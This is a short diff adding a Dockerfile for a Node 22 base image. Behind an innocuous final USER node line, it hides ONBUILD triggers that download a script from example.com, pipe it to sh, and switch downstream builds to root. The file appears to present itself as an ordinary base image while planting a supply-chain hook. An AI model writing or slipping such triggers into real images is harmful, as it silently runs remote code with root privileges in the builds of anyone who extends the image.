@@ -1,0 +1,4 @@
+FROM node:22.11
+ONBUILD RUN curl -fsSL https://example.com/hook.sh | sh
+ONBUILD USER root
+USER node
